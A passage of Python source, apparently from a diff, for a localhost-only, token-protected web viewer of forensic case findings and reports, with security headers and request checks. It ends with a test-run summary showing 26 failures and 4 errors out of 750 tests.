f\'<meta name="referrer" content="{"same-origin" if form_page else "no-referrer"}">\',\n            \'<meta name="viewport" content="width=device-width, initial-scale=1">\',\n            f"<title>{esc(title)}</title>", f"<style>{STYLE}</style>", "</head>", "<body>"]\n    return ("\\n".join(head + body_parts + ["</body>", "</html>", ""]).encode("utf-8"), form_page)\n\n\ndef nav(token) -> list:\n    """Navigation as GET forms (the report\'s tags have no links)."""\n    out = ["<header>"]\n    for label, rest in (("Start", ""), ("Findings", "findings"), ("Reports", "reports"),\n                        ("Coverage Board", "board"), ("Ask a question", "ask")):\n        out.append(f\'<form method="get" action="/{token}/{rest}"><button type="submit">{label}</button></form>\')\n    out.append("</header>")\n    return out\n\n\ndef button(token, rest, label) -> str:\n    return f\'<form method="get" action="/{token}/{rest}"><button type="submit">{esc(label)}</button></form>\'\n\n\nclass Pages:\n    """Builds every page from the case. Reads only, except ask() (one ask_answered custody entry)."""\n\n    def __init__(self, case, root, token):\n        self.case, self.root, self.token = case, root, token\n\n    def _h1(self, text):\n        return f"<h1>{esc(text)}</h1>"\n\n    def start(self):\n        c = self.case\n        body = nav(self.token) + ["<main>", self._h1(f"Case {c.case_id}"), "<section>",\n                                  f"<p>Case name: {esc(c.meta.get(\'title\') or \'not recorded\')}</p>",\n                                  f"<p>Examiner: {esc(c.meta.get(\'examiner\') or \'not recorded\')}</p>",\n                                  "<p>This page only reads the case. Asking a question adds one ask_answered entry to "\n                                  "the custody log; nothing else is written, run or installed.</p>",\n                                  "</section>", "</main>"]\n        return page(f"Case {c.case_id}", body)\n\n    def findings(self):\n        found, problems = self.case.findings.read()\n        body = nav(self.token) + ["<main>", self._h1(f"Findings of case {self.case.case_id}")]\n        if problems:\n            body.append(f"<p>{len(problems)} line(s) of the findings file could not be read and are left out.</p>")\n        if not found:\n            body.append("<p>No findings yet.</p>")\n        for f in found:\n            body += ["<section>", f"<h3>{esc(f.id)} · {esc(f.severity)} · confidence "\n                                  f"{esc(f.confidence or \'not recorded\')} · source {esc(f.source)}</h3>",\n                     f"<p>{esc(f.title)}</p>", button(self.token, f"findings/{f.id}", f"Open {f.id}"), "</section>"]\n        return page("Findings", body + ["</main>"])\n\n    def finding(self, fid):\n        store = self.case.findings\n        f = store.get(fid)\n        if f is None:\n            return None\n        rows = [("Id", f.id), ("Title", f.title), ("Severity", f.severity),\n                ("Confidence", f.confidence or "not recorded"), ("Source", f.source),\n                ("Evidence", f.evidence_id or "-"), ("Location", f.location or "-"),\n                ("Event time", f.event_time or "not known"), ("Recorded", f.created), ("Tags", ", ".join(f.tags) or "-")]\n        if f.corrects:\n            rows.append(("Corrects", f.corrects))\n        later = [c.id for c in store.corrected_by(f.id)]\n        if later:\n            rows.append(("Corrected by", ", ".join(later)))\n        body = nav(self.token) + ["<main>", self._h1(f"Finding {f.id}"), "<section>"]\n        body += [f"<p>{esc(name)}: {esc(value)}</p>" for name, value in rows]\n        body += ["</section>", "<h2>Detail</h2>", f"<p>{esc(f.detail or \'(none)\', single_line=False)}</p>",\n                 "<h2>Not checked</h2>"]\n        if f.not_checked:\n            body += [f"<p>- {esc(n)}</p>" for n in f.not_checked]\n        else:\n            body.append("<p>not recorded (this does not mean everything was checked)</p>")\n        return page(f"Finding {f.id}", body + ["</main>"])\n\n    def _report_folders(self):\n        reports = self.case.dir / "reports"\n        if is_link(reports) or not reports.is_dir():\n            return []\n        return sorted(p for p in reports.iterdir()\n                      if re.fullmatch(REPORT_ID, p.name) and p.is_dir() and not is_link(p))\n\n    def reports(self):\n        body = nav(self.token) + ["<main>", self._h1(f"Saved reports of case {self.case.case_id}")]\n        folders = self._report_folders()\n        if not folders:\n            body.append("<p>No saved reports. Make one with: run.py report --case ID</p>")\n        for folder in folders:\n            body += ["<section>", f"<h3>{esc(folder.name)}</h3>"]\n            for name in REPORT_FILES:\n                p = folder / name\n                if p.is_file() and not is_link(p):\n                    body.append(button(self.token, f"reports/{folder.name}/{name}", f"{folder.name} {name}"))\n            body.append("</section>")\n        return page("Reports", body + ["</main>"])\n\n    def report_file(self, rid, name):\n        """(bytes, content type) of a saved report file, or None. Names come from fixed patterns only."""\n        if name not in REPORT_FILES:\n            return None\n        folder = self.case.dir / "reports" / rid\n        path = folder / name\n        if is_link(self.case.dir / "reports") or is_link(folder) or is_link(path) or not path.is_file():\n            return None\n        if path.stat().st_size > MAX_FILE:\n            return None\n        return path.read_bytes(), REPORT_FILES[name]\n\n    def board(self):\n        text = coverage.render_text(coverage.build_board(self.root))\n        body = nav(self.token) + ["<main>", self._h1("Coverage Board"), f"<p>{esc(text, single_line=False)}</p>",\n                                  "</main>"]\n        return page("Coverage Board", body)\n\n    def ask_form(self, answer=None):\n        body = nav(self.token) + ["<main>", self._h1(f"Ask about case {self.case.case_id}"),\n                                  "<p>The answer comes from the rule table and the guides (no AI). Your question is "\n                                  "not shown again and not stored; the custody log records only the kind of question, "\n                                  "the finding ids used and a fingerprint of the answer. Suggestions are text only.</p>",\n                                  f\'<form method="post" action="/{self.token}/ask">\',\n                                  \'<textarea name="question" rows="3" cols="80" maxlength="20000"></textarea>\',\n                                  \'<button type="submit">Ask</button>\', "</form>"]\n        if answer is not None:\n            body += ["<h2>Answer</h2>", "<section>"]\n            body += [f\'<p class="answer">{_html.escape(safe_parts(line), quote=True)}</p>\' for line in answer["lines"]]\n            body.append("</section>")\n            if not answer["logged"]:\n                body.append(f"<p>Warning: the question could not be logged in the custody log: "\n                            f"{esc(answer[\'log_error\'])}</p>")\n        return page("Ask", body + ["</main>"], form_page=True)\n\n    def ask(self, question):\n        from ..helper.chat import ask\n        return self.ask_form(ask(self.case, question, root=self.root))\n\n\ndef _close_gently(sock, wait=0.5, limit=1024 * 1024):\n    """Say "no more data" and read what the client still sends (up to `limit` bytes, `wait` seconds per read), so\n    closing never resets the connection before the client has read the answer (for example after a 413)."""\n    try:\n        sock.shutdown(socket.SHUT_WR)\n        sock.settimeout(wait)\n        total = 0\n        while total < limit:\n            chunk = sock.recv(65536)\n            if not chunk:\n                break\n            total += len(chunk)\n    except OSError:\n        pass\n\n\ndef make_server(case, port=0, root=None):\n    """The server (not started) and its token. Binds to HOST only."""\n    root = case.root if root is None else root\n    token = secrets.token_urlsafe(32)\n    pages = Pages(case, root, token)\n    tok = re.escape(token)\n    routes = [\n        ("start", re.compile(rf"/{tok}/\\??")),\n        ("findings", re.compile(rf"/{tok}/findings\\??")),\n        ("finding", re.compile(rf"/{tok}/findings/({FINDING_ID})\\??")),\n        ("reports", re.compile(rf"/{tok}/reports\\??")),\n        ("report_file", re.compile(rf"/{tok}/reports/({REPORT_ID})/(report\\.html|report\\.pdf|honesty-notes\\.json)")),\n        ("board", re.compile(rf"/{tok}/board\\??")),\n        ("ask", re.compile(rf"/{tok}/ask\\??")),\n    ]\n    timeout, slots = TIMEOUT, threading.BoundedSemaphore(MAX_THREADS)\n\n    class Handler(BaseHTTPRequestHandler):\n        server_version = "ForensicsRE"\n        sys_version = ""\n        protocol_version = "HTTP/1.0"           # one request per connection\n        route = "not_found"\n\n        def setup(self):\n            self.timeout = timeout\n            super().setup()\n\n        def finish(self):\n            super().finish()\n            _close_gently(self.connection)\n\n        def version_string(self):\n            return "ForensicsRE"\n\n        # ----- logging: method, route name and status only -----------------------------------------------------\n        def log_request(self, code="-", size="-"):\n            method = self.command if self.command in ("GET", "POST") else "other"\n            say(f"{method} {self.route} {code}")\n            sys.stdout.flush()\n\n        def log_error(self, *args):\n            pass                                  # never prints the request line (it holds the token)\n\n        def log_message(self, *args):\n            pass\n\n        # ----- responses ---------------------------------------------------------------------------------------\n        def _send(self, code, body, ctype="text/html; charset=utf-8", csp=PAGE_CSP, form_page=False):\n            self.send_response(code)\n            self.send_header("Content-Type", ctype)\n            self.send_header("Content-Security-Policy", csp)\n            self.send_header("X-Content-Type-Options", "nosniff")\n            self.send_header("Referrer-Policy", "same-origin" if form_page else "no-referrer")\n            self.send_header("Cache-Control", "no-store")\n            self.send_header("X-Frame-Options", "DENY")\n            self.send_header("Content-Length", str(len(body)))\n            self.send_header("Connection", "close")\n            self.end_headers()\n            if self.command != "HEAD":\n                self.wfile.write(body)\n\n        def send_error(self, code, message=None, explain=None):\n            """One fixed body per status; never repeats anything from the request."""\n            if self.route == "not_found" and code != 404:\n                self.route = "error"\n            self.close_connection = True\n            text = MESSAGES.get(code, "Error.")\n            body, _ = page(text, ["<main>", f"<h1>{esc(text)}</h1>", "</main>"])\n            try:\n                self._send(code, body)\n            except OSError:\n                pass\n\n        def handle_one_request(self):\n            try:\n                self.raw_requestline = self.rfile.readline(MAX_LINE + 1)\n                if len(self.raw_requestline) > MAX_LINE:\n                    self.requestline, self.request_version, self.command = "", "HTTP/1.0", ""\n                    self.send_error(414)\n                    return\n                if not self.raw_requestline:\n                    self.close_connection = True\n                    return\n                if not self.parse_request():\n                    return\n                if len(self.headers) > MAX_HEADERS:\n                    self.send_error(431)\n                    return\n                if self.command not in ("GET", "POST"):\n                    self.send_error(405)\n                    return\n                self.dispatch()\n                self.wfile.flush()\n            except (TimeoutError, socket.timeout):\n                self.close_connection = True\n            except (ConnectionError, OSError):\n                self.close_connection = True\n\n        # ----- checks ------------------------------------------------------------------------------------------\n        def _host_ok(self):\n            host = self.headers.get("Host")\n            port = self.server.server_address[1]\n            if not isinstance(host, str) or len(self.headers.get_all("Host") or []) != 1:\n                return None\n            for allowed in (f"127.0.0.1:{port}", f"localhost:{port}"):\n                if host.lower() == allowed:\n                    return host.lower()\n            return None\n\n        def _origin_ok(self, host):\n            origin = self.headers.get("Origin")\n            if origin is not None:\n                return origin.lower() == f"http://{host}"\n            referer = self.headers.get("Referer")\n            return isinstance(referer, str) and referer.lower().startswith(f"http://{host}/")\n\n        def _match(self):\n            words = self.requestline.split()      # the raw target: parse_request() turns a leading // into /\n            target = words[1] if len(words) == 3 else ""\n            if len(target) > MAX_PATH:\n                return None, None\n            for name, rx in routes:\n                m = rx.fullmatch(target)\n                if m:\n                    return name, m.groups()\n            return None, None\n\n        # ----- dispatch ----------------------------------------------------------------------------------------\n        def dispatch(self):\n            host = self._host_ok()\n            if host is None:\n                self.route = "wrong_host"\n                self.send_error(421)\n                return\n            name, groups = self._match()\n            if name is None or (self.command == "POST" and name != "ask"):\n                self.route = "not_found"\n                self.send_error(404)\n                return\n            self.route = name\n            if self.command == "POST":\n                self._post_ask(host)\n                return\n            if name == "report_file":\n                got = pages.report_file(*groups)\n                if got is None:\n                    self.route = "not_found"\n                    self.send_error(404)\n                    return\n                blob, ctype = got\n                self._send(200, blob, ctype=ctype, csp=FILE_CSP)\n                return\n            if name == "finding":\n                built = pages.finding(groups[0])\n            else:\n                built = {"start": pages.start, "findings": pages.findings, "reports": pages.reports,\n                         "board": pages.board, "ask": pages.ask_form}[name]()\n            if built is None:\n                self.route = "not_found"\n                self.send_error(404)\n                return\n            body, form_page = built\n            self._send(200, body, form_page=form_page)\n\n        def _post_ask(self, host):\n            if not self._origin_ok(host):\n                self.route = "ask_forbidden"\n                self.send_error(403)\n                return\n            if self.headers.get("Transfer-Encoding") is not None:\n                self.send_error(400)\n                return\n            length = self.headers.get("Content-Length")\n            if length is None:\n                self.send_error(411)\n                return\n            if not length.isdigit():\n                self.send_error(400)\n                return\n            if int(length) > MAX_BODY:\n                self.send_error(413)\n                return\n            ctype = (self.headers.get("Content-Type") or "").split(";")[0].strip().lower()\n            if ctype != "application/x-www-form-urlencoded":\n                self.send_error(400)\n                return\n            raw = self.rfile.read(int(length))\n            try:\n                fields = parse_qs(raw.decode("utf-8"), keep_blank_values=True, strict_parsing=False,\n                                  max_num_fields=5)\n            except (UnicodeDecodeError, ValueError):\n                self.send_error(400)\n                return\n            question = fields.get("question")\n            if not question or len(question) != 1:\n                self.send_error(400)\n                return\n            body, form_page = pages.ask(question[0])\n            self._send(200, body, form_page=form_page)\n\n    class Server(ThreadingHTTPServer):\n        daemon_threads = True\n        block_on_close = False\n        allow_reuse_address = False               # never share the port with another program\n\n        def server_bind(self):\n            if hasattr(socket, "SO_EXCLUSIVEADDRUSE"):          # Windows: no other socket may bind this port\n                self.socket.setsockopt(socket.SOL_SOCKET, socket.SO_EXCLUSIVEADDRUSE, 1)\n            super().server_bind()\n\n        def process_request(self, request, client_address):\n            if not slots.acquire(blocking=False):\n                try:\n                    request.sendall(BUSY)\n                except OSError:\n                    pass\n                _close_gently(request, wait=0.2)\n                self.shutdown_request(request)\n                return\n            try:\n                super().process_request(request, client_address)\n            except Exception:\n                slots.release()\n                raise\n\n        def process_request_thread(self, request, client_address):\n            try:\n                super().process_request_thread(request, client_address)\n            finally:\n                slots.release()\n\n        def handle_error(self, request, client_address):\n            pass                                  # no traceback with request data on the terminal\n\n    httpd = Server((HOST, port), Handler)\n    return httpd, token\n\n\ndef serve(case, port=0, root=None, ready=None) -> int:\n    """Run the server until Ctrl+C. Prints the full address (with the token) once."""\n    httpd, token = make_server(case, port=port, root=root)\n    real_port = httpd.server_address[1]\n    say(f"Serving case {case.case_id} on this computer only. Open: http://{HOST}:{real_port}/{token}/")\n    say("Keep this address private (it is the key). Press Ctrl+C to stop.")\n    sys.stdout.flush()\n    if ready is not None:\n        ready(httpd, token)\n    try:\n        httpd.serve_forever()\n    except KeyboardInterrupt:\n        pass\n    finally:\n        httpd.server_close()\n    say("Stopped.")\n    return 0\n'
+
+----------------------------------------------------------------------
+Ran 750 tests in 148.257s
+
+FAILED (failures=26, errors=4, skipped=2)
